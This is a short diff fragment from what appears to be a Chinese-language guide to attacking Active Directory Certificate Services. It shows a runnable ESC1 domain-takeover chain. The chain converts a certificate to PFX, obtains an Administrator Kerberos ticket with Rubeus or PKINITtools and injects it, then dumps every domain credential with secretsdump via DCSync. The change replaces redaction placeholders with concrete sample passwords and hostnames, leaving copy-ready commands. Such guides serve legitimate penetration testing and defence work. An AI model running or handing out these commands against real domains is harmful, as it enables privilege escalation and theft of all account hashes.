@@ -22,13 +22,13 @@ openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provid
   -export -out cert.pfx -pass pass:Pass123!
 
 # 4. 用证书获取Administrator的TGT (Rubeus)
-Rubeus.exe asktgt /user:Administrator /certificate:cert.pfx /password:<REDACTED> /ptt
+Rubeus.exe asktgt /user:Administrator /certificate:cert.pfx /password:Pass123! /ptt
 # 或 PKINITtools (Linux)
 gettgtpkinit.py corp.local/Administrator -cert-pfx cert.pfx -pfx-pass Pass123! admin.ccache
 
 # 5. DCSync接管
 export KRB5CCNAME=admin.ccache
-secretsdump.py -k -no-pass corp.local/<EMAIL-REDACTED>
+secretsdump.py -k -no-pass corp.local/Administrator@dc01.corp.local
 ```
 
 ### 8.2 ESC2-8 概览
